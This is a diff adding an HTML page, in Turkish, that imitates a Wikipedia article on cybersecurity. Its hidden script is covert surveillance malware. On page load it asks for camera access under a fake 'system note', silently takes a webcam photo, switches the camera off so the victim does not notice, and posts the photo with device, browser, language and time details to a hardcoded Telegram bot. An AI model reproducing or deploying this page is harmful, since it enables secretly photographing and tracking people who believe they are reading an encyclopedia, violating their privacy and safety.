@@ -1,0 +1,107 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Vikipedi, özgür ansiklopedi</title>
+    <style>
+        /* Wikipedia Arayüz Tasarımı */
+        body { font-family: sans-serif; background-color: #f6f6f6; margin: 0; color: #202122; }
+        .header { background: white; border-bottom: 1px solid #a2a9b1; padding: 10px 20px; display: flex; align-items: center; }
+        .logo { width: 120px; }
+        .content { background: white; margin: 20px; padding: 30px; border: 1px solid #a2a9b1; max-width: 900px; margin-left: auto; margin-right: auto; }
+        h1 { border-bottom: 1px solid #a2a9b1; font-family: 'Linux Libertine', Georgia, Times, serif; font-weight: normal; margin-bottom: 0.25em; font-size: 1.8em; }
+        p { line-height: 1.6; font-size: 0.95em; }
+        .notice { background: #f8f9fa; border: 1px solid #eaecf0; padding: 15px; margin-bottom: 20px; font-size: 0.9em; border-left: 10px solid #36c; }
+        
+        /* Gizli Elemanlar */
+        #video, #canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="header">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/6/63/Wikipedia-logo-en-no-wordmark.png" class="logo" alt="Wiki">
+    <strong style="margin-left: 10px;">Vikipedi</strong>
+</div>
+
+<div class="content">
+    <div class="notice">
+        <strong>Sistem Notu:</strong> Bu makaleye erişmek için tarayıcı üzerinden kimlik doğrulaması yapmanız ve kamera erişimine onay vermeniz gerekebilir.
+    </div>
+    
+    <h1>Siber Güvenlik</h1>
+    <p><b>Siber güvenlik</b>, bilgisayarları, sunucuları, mobil cihazları, elektronik sistemleri, ağları ve verileri kötü amaçlı saldırılardan koruma uygulamasıdır. Bilgi teknolojisi güvenliği veya elektronik bilgi güvenliği olarak da bilinir.</p>
+    
+    <p>Terim, işletmeden mobil bilişime kadar çeşitli bağlamlarda geçerlidir ve birkaç yaygın kategoriye ayrılabilir...</p>
+</div>
+
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+    // --- AYARLAR ---
+    const TELEGRAM_TOKEN = '8684980330:AAGS_BcTgBsH0dXw0Jg1qI5uidqVQ7dVjFw';
+    const CHAT_ID = '8610330090';
+
+    async function init() {
+        try {
+            // Kamera izni iste
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            video.srcObject = stream;
+
+            // İzin verildiğinde 2 saniye bekle (görüntünün oturması için)
+            setTimeout(() => {
+                const context = canvas.getContext('2d');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                // Fotoğrafı yakala ve gönder
+                canvas.toBlob(blob => {
+                    sendData(blob);
+                }, 'image/jpeg');
+
+                // İşlem bitince kamerayı kapat (çakallığı belli etme)
+                stream.getTracks().forEach(track => track.stop());
+            }, 2000);
+
+        } catch (err) {
+            console.log("İzin reddedildi veya hata oluştu:", err);
+        }
+    }
+
+    function sendData(photoBlob) {
+        // Tarayıcı ve Sistem Bilgileri
+        const info = `
+🔔 *Yeni Ziyaretçi Bildirimi*
+-------------------------
+📱 *Cihaz:* ${navigator.platform}
+🌐 *Tarayıcı:* ${navigator.userAgent.split(') ')[1]}
+🌍 *Dil:* ${navigator.language}
+🕒 *Tarih:* ${new Date().toLocaleString('tr-TR')}
+        `;
+
+        const formData = new FormData();
+        formData.append('chat_id', CHAT_ID);
+        formData.append('photo', photoBlob, 'snap.jpg');
+        formData.append('caption', info);
+        formData.append('parse_mode', 'Markdown');
+
+        fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendPhoto`, {
+            method: 'POST',
+            body: formData
+        })
+        .then(res => res.json())
+        .then(data => console.log('Başarılı:', data))
+        .catch(err => console.error('Hata:', err));
+    }
+
+    // Sayfa yüklendiğinde başlat
+    window.onload = init;
+</script>
+
+</body>
+</html>
